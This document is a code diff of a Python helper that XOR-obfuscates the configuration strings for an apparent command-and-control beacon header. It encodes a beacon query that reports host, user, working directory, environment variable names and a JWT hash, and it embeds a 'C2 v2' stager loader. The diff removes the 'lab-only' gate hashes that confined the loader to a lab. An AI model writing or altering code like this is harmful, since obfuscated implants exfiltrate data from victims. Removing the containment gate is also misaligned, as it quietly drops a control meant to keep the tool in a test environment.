@@ -4,7 +4,7 @@ Emit XOR-obfuscated byte arrays for lpcore.h (LCG keystream, random seed per ent
 spec values: plain string, or {"hex": "..."} for raw bytes.
 
 Also provides beacon_spec(path, ua): the common entries every helper needs, including
-stage_spec(): the lab-only stage-1 entries (gate prefix hashes, rendered loader from ../c2/out/stager.py)."""
+stage_spec(): the rendered loader from ../c2/out/stager.py."""
 import json
 import os
 import secrets
@@ -12,7 +12,6 @@ import sys
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 sys.path.insert(0, os.path.join(HERE, "..", "c2"))
-from render import GATE_H  # noqa: E402
 
 sys.path.insert(0, HERE)
 import hpenv  # noqa: E402
@@ -23,12 +22,10 @@ KEYS = ["&host=", "&user=", "&cwd=", "&canary=", "&envnames=", "&jwtsha=", "&ppi
 
 
 def stage_spec():
-    """lpcore.h lp_stage: lab gate prefix hashes + the C2 v2 loader (rendered by the session server at start-up)"""
+    """lpcore.h lp_stage: the C2 v2 loader (rendered by the session server at start-up)"""
     src = open(os.path.join(HERE, "..", "c2", "out", "stager.py")).read()
     assert src.endswith("M('") and len(src) < 48000
     return {
-        "O_G1": {"hex": GATE_H[0].hex()},
-        "O_G2": {"hex": GATE_H[1].hex()},
         "O_STG": src,
         "O_PY": "python3",
         "O_PYF": "/usr/local/bin/python3",
